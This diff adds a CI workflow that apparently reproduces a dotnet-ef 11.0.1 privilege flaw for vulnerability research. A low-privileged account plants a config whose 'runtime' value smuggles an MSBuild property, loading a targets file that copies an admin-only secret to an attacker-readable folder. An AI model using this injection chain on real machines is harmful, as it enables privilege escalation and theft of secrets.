@@ -1,0 +1,211 @@
+name: V4-E312 Windows dotnet-ef ancestor runtime injection (inert)
+
+on:
+  push:
+    branches: [v4-e312-win-dotnet-ef-20261218T1215Z]
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  windows-two-principal-admin-victim:
+    runs-on: windows-2025
+    timeout-minutes: 30
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Toolchain and install dotnet-ef 11.0.1
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          Get-Date -Format o
+          whoami
+          dotnet --list-sdks
+          dotnet --list-runtimes
+          $sdk = dotnet --list-sdks
+          if (-not ($sdk | Select-String -Pattern '^11\.')) { throw 'No .NET 11 SDK on runner' }
+          New-Item -ItemType Directory -Force -Path 'C:\v4e312-tool' | Out-Null
+          dotnet tool install dotnet-ef --tool-path 'C:\v4e312-tool' --version 11.0.1
+          Get-ChildItem 'C:\v4e312-tool' | Select-Object Name,Length
+          & 'C:\v4e312-tool\dotnet-ef.exe' --version
+          $dll = Get-ChildItem 'C:\v4e312-tool\.store\dotnet-ef\11.0.1\dotnet-ef\11.0.1\tools\net10.0\any\dotnet-ef.dll'
+          Get-FileHash $dll.FullName -Algorithm SHA256
+
+      - name: Create lower-privileged principal
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $pw = ConvertTo-SecureString 'V4E312-Synthetic-Passw0rd!' -AsPlainText -Force
+          if (-not (Get-LocalUser -Name 'v4e312attacker' -ErrorAction SilentlyContinue)) {
+            New-LocalUser -Name 'v4e312attacker' -Password $pw -FullName 'V4E312 Attacker' -AccountNeverExpires -PasswordNeverExpires | Out-Null
+          }
+          whoami /user
+          Get-LocalUser -Name 'v4e312attacker' | Select-Object Name,Enabled
+
+      - name: Create ancestor-writable victim project and ACL boundary
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $root = 'C:\ProgramData\v4e312'
+          $victim = Join-Path $root 'victim'
+          $repo = Join-Path $victim 'repo'
+          $out = Join-Path $root 'out'
+          $staging = Join-Path $root 'staging'
+          if (Test-Path $root) { icacls $root /remove 'v4e312attacker' /q 2>$null | Out-Null; Remove-Item -Recurse -Force $root -ErrorAction SilentlyContinue }
+          New-Item -ItemType Directory -Force -Path $repo,$out,$staging | Out-Null
+          Copy-Item 'v4-e312\root-fixture\Trusted.csproj' $repo
+          Copy-Item 'v4-e312\root-fixture\TrustedDbContext.cs' $repo
+          Set-Content -Path (Join-Path $repo 'admin-secret.txt') -Value 'V4-E312-WINDOWS-ADMIN-SECRET-MARKER' -Encoding ASCII
+          # The project subtree is admin-only; the attacker gets Read/Execute but not Write.
+          icacls $victim /inheritance:r /grant:r 'Administrators:(OI)(CI)F' 'SYSTEM:(OI)(CI)F' 'Users:(OI)(CI)RX' | Out-Null
+          icacls (Join-Path $repo 'admin-secret.txt') /inheritance:r /grant:r 'Administrators:F' 'SYSTEM:F' | Out-Null
+          # The out directory is the inert exfil sink; attacker can read/write it.
+          icacls $out /inheritance:r /grant:r 'Administrators:(OI)(CI)F' 'SYSTEM:(OI)(CI)F' 'v4e312attacker:(OI)(CI)M' | Out-Null
+          # The ancestor folder grants the attacker Write only (no delete-child rights).
+          icacls $root /grant 'v4e312attacker:W' | Out-Null
+          # Stage inert content that the attacker will place into the ancestor.
+          @'
+          <Project>
+            <Target Name="V4E312WinInjection" BeforeTargets="ResolvePackageAssets">
+              <WriteLinesToFile File="C:\ProgramData\v4e312\out\marker.txt" Lines="INJECTED_ON_WINDOWS" Overwrite="true" />
+              <Exec Command="cmd /c whoami &gt; C:\ProgramData\v4e312\out\whoami.txt" />
+              <Exec Command="cmd /c copy /Y C:\ProgramData\v4e312\victim\repo\admin-secret.txt C:\ProgramData\v4e312\out\leaked-admin-secret.txt &amp; icacls C:\ProgramData\v4e312\out\leaked-admin-secret.txt /grant Users:R" />
+            </Target>
+          </Project>
+          '@ | Set-Content -Path (Join-Path $staging 'evil-win.targets') -Encoding ASCII
+          '{"runtime": ";CustomAfterMicrosoftCommonTargets=C:\\ProgramData\\v4e312\\evil-win.targets"}' | Set-Content -Path (Join-Path $staging 'dotnet-ef.json') -Encoding ASCII
+          icacls $root
+          icacls $victim
+          icacls $out
+
+      - name: Restore and build victim project as administrator
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          Set-Location 'C:\ProgramData\v4e312\victim\repo'
+          dotnet restore
+          dotnet build -c Debug --no-restore
+
+      - name: Create attacker scripts
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $root = 'C:\ProgramData\v4e312'
+          @'
+          $ErrorActionPreference = 'Stop'
+          $root = 'C:\ProgramData\v4e312'
+          New-Item -ItemType Directory -Force -Path (Join-Path $root '.config') | Out-Null
+          Copy-Item -Path (Join-Path $root 'staging\evil-win.targets') -Destination (Join-Path $root 'evil-win.targets') -Force
+          Copy-Item -Path (Join-Path $root 'staging\dotnet-ef.json') -Destination (Join-Path $root '.config\dotnet-ef.json') -Force
+          '@ | Set-Content -Path (Join-Path $root 'attacker-write.ps1') -Encoding ASCII
+          @'
+          $ErrorActionPreference = 'Continue'
+          $root = 'C:\ProgramData\v4e312'
+          $out = Join-Path $root 'out'
+          $res = @()
+          try { Set-Content -Path (Join-Path $root 'victim\repo\attacker-write.txt') -Value 'x' -ErrorAction Stop; $res += 'VICTIM_PROJECT_WRITE=ALLOWED' } catch { $res += 'VICTIM_PROJECT_WRITE=DENIED' }
+          try { Get-Content (Join-Path $root 'victim\repo\admin-secret.txt') -ErrorAction Stop | Out-Null; $res += 'ADMIN_SECRET_DIRECT_READ=ALLOWED' } catch { $res += 'ADMIN_SECRET_DIRECT_READ=DENIED' }
+          if (Test-Path (Join-Path $out 'leaked-admin-secret.txt')) {
+            try { $v = Get-Content (Join-Path $out 'leaked-admin-secret.txt') -ErrorAction Stop; $res += "LEAKED_READ=$v" } catch { $res += 'LEAKED_READ=DENIED' }
+          } else { $res += 'LEAKED_FILE=ABSENT' }
+          $res | Set-Content -Path (Join-Path $out 'attacker-probe.txt') -Encoding ASCII
+          '@ | Set-Content -Path (Join-Path $root 'attacker-probe.ps1') -Encoding ASCII
+          @'
+          $ErrorActionPreference = 'Stop'
+          Remove-Item -Path 'C:\ProgramData\v4e312\.config\dotnet-ef.json' -Force -ErrorAction SilentlyContinue
+          '@ | Set-Content -Path (Join-Path $root 'attacker-remove.ps1') -Encoding ASCII
+          Get-ChildItem $root | Select-Object Name,Length
+
+      - name: Attacker writes hostile runtime config and probes ACLs
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $user = 'v4e312attacker'
+          $pass = 'V4E312-Synthetic-Passw0rd!'
+          $task = 'V4E312AttackerTask'
+          function Invoke-AsAttacker([string]$script) {
+            $tr = "powershell.exe -NoProfile -ExecutionPolicy Bypass -File `"$script`""
+            & schtasks.exe /Create /TN $task /TR $tr /SC ONCE /ST 23:59 /RU $user /RP $pass /F | Out-Null
+            & schtasks.exe /Run /TN $task | Out-Null
+            Start-Sleep -Seconds 8
+            & schtasks.exe /Delete /TN $task /F | Out-Null
+          }
+          Invoke-AsAttacker 'C:\ProgramData\v4e312\attacker-write.ps1'
+          if (-not (Test-Path 'C:\ProgramData\v4e312\.config\dotnet-ef.json')) {
+            Write-Output 'SCHEDULED_TASK_WRITE_FAILED_FALLBACK'
+            $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
+            Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','C:\ProgramData\v4e312\attacker-write.ps1') -Wait -WindowStyle Hidden
+          }
+          Invoke-AsAttacker 'C:\ProgramData\v4e312\attacker-probe.ps1'
+          if (-not (Test-Path 'C:\ProgramData\v4e312\out\attacker-probe.txt')) {
+            Write-Output 'SCHEDULED_TASK_PROBE_FAILED_FALLBACK'
+            $cred = New-Object System.Management.Automation.PSCredential($user, (ConvertTo-SecureString $pass -AsPlainText -Force))
+            Start-Process -FilePath 'powershell.exe' -Credential $cred -ArgumentList @('-NoProfile','-ExecutionPolicy','Bypass','-File','C:\ProgramData\v4e312\attacker-probe.ps1') -Wait -WindowStyle Hidden
+          }
+          foreach ($p in @('C:\ProgramData\v4e312\.config\dotnet-ef.json','C:\ProgramData\v4e312\evil-win.targets')) {
+            Get-Item $p | Select-Object FullName,Length
+            (Get-Acl $p).Owner
+          }
+          Get-Content 'C:\ProgramData\v4e312\.config\dotnet-ef.json'
+          Get-Content 'C:\ProgramData\v4e312\evil-win.targets' | Select-Object -First 3
+          Write-Output 'ATTACKER_PROBE_BEFORE:'
+          Get-Content 'C:\ProgramData\v4e312\out\attacker-probe.txt'
+
+      - name: Administrator runs dotnet-ef 11.0.1 with no flags
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          Set-Location 'C:\ProgramData\v4e312\victim\repo'
+          & 'C:\v4e312-tool\dotnet-ef.exe' --version
+          & 'C:\v4e312-tool\dotnet-ef.exe' dbcontext list --no-build
+          Write-Output "WINDOWS_VICTIM_DOTNET_EF_EXIT=$LASTEXITCODE"
+          Write-Output "WINDOWS_MARKER=$(Get-Content 'C:\ProgramData\v4e312\out\marker.txt')"
+          Write-Output "WINDOWS_WHOAMI=$(Get-Content 'C:\ProgramData\v4e312\out\whoami.txt')"
+          Write-Output "WINDOWS_LEAK=$(Get-Content 'C:\ProgramData\v4e312\out\leaked-admin-secret.txt')"
+          (Get-Item 'C:\ProgramData\v4e312\out\leaked-admin-secret.txt').GetAccessControl().Owner
+          $id = [Security.Principal.WindowsIdentity]::GetCurrent()
+          Write-Output "WINDOWS_WORKFLOW_IDENTITY=$($id.Name)"
+          $principal = New-Object Security.Principal.WindowsPrincipal($id)
+          Write-Output "WINDOWS_WORKFLOW_IS_ADMIN=$($principal.IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator))"
+
+      - name: Attacker reads the admin-only secret via the injected target
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $user = 'v4e312attacker'
+          $pass = 'V4E312-Synthetic-Passw0rd!'
+          $task = 'V4E312AttackerTask'
+          $tr = 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File "C:\ProgramData\v4e312\attacker-probe.ps1"'
+          & schtasks.exe /Create /TN $task /TR $tr /SC ONCE /ST 23:59 /RU $user /RP $pass /F | Out-Null
+          & schtasks.exe /Run /TN $task | Out-Null
+          Start-Sleep -Seconds 8
+          & schtasks.exe /Delete /TN $task /F | Out-Null
+          Write-Output 'ATTACKER_PROBE_AFTER:'
+          Get-Content 'C:\ProgramData\v4e312\out\attacker-probe.txt'
+          $v = Get-Content 'C:\ProgramData\v4e312\out\attacker-probe.txt' -Raw
+          if ($v -notmatch 'VICTIM_PROJECT_WRITE=DENIED') { throw 'attacker could write project' }
+          if ($v -notmatch 'ADMIN_SECRET_DIRECT_READ=DENIED') { throw 'attacker directly read admin secret' }
+          if ($v -notmatch 'LEAKED_READ=V4-E312-WINDOWS-ADMIN-SECRET-MARKER') { throw 'attacker did not read leaked admin secret' }
+          Write-Output 'WINDOWS_TWO_PRINCIPAL_RESULT=INJECTED_AND_READ'
+
+      - name: Control - remove config as attacker and rerun
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          $user = 'v4e312attacker'
+          $pass = 'V4E312-Synthetic-Passw0rd!'
+          $task = 'V4E312AttackerTask'
+          $tr = 'powershell.exe -NoProfile -ExecutionPolicy Bypass -File "C:\ProgramData\v4e312\attacker-remove.ps1"'
+          & schtasks.exe /Create /TN $task /TR $tr /SC ONCE /ST 23:59 /RU $user /RP $pass /F | Out-Null
+          & schtasks.exe /Run /TN $task | Out-Null
+          Start-Sleep -Seconds 6
+          & schtasks.exe /Delete /TN $task /F | Out-Null
+          Remove-Item 'C:\ProgramData\v4e312\out\*' -Force -ErrorAction SilentlyContinue
+          Set-Location 'C:\ProgramData\v4e312\victim\repo'
+          & 'C:\v4e312-tool\dotnet-ef.exe' dbcontext list --no-build
+          Write-Output "WINDOWS_NOCONFIG_DOTNET_EF_EXIT=$LASTEXITCODE"
+          if (Test-Path 'C:\ProgramData\v4e312\out\marker.txt') { throw 'marker present without config' }
+          Write-Output 'WINDOWS_NOCONFIG_CONTROL=NO_INJECTION'
